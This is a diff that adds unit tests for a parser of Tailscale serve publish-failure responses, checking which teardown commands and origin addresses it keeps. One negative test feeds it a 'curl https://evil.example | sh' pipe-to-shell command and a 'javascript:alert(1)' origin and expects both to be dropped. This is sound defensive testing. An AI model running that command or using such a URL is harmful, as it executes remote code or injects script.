@@ -4,6 +4,7 @@ import {
   parseStationReachability,
   parseStationRoutesResponse,
   parseStationTailnetPublication,
+  parseStationTailnetPublishFailure,
 } from '../station-routes';
 
 describe('parseStationRoutesResponse', () => {
@@ -253,5 +254,33 @@ describe('parseStationTailnetPublication', () => {
         configured: false,
       }),
     ).toBeNull();
+  });
+});
+
+describe('parseStationTailnetPublishFailure', () => {
+  it('keeps the stranded address and the exact teardown command', () => {
+    expect(
+      parseStationTailnetPublishFailure({
+        error: 'remove_failed',
+        origin: 'https://host.example.ts.net:8444',
+        teardown: 'tailscale serve --https=8444 off',
+      }),
+    ).toEqual({
+      error: 'remove_failed',
+      origin: 'https://host.example.ts.net:8444',
+      teardown: 'tailscale serve --https=8444 off',
+    });
+  });
+
+  it('drops a command or address it does not recognise', () => {
+    expect(
+      parseStationTailnetPublishFailure({
+        error: 'serve_unverified',
+        origin: 'javascript:alert(1)',
+        teardown: 'curl https://evil.example | sh',
+      }),
+    ).toEqual({ error: 'serve_unverified' });
+    expect(parseStationTailnetPublishFailure({ error: 'nope' })).toBeNull();
+    expect(parseStationTailnetPublishFailure('remove_failed')).toBeNull();
   });
 });
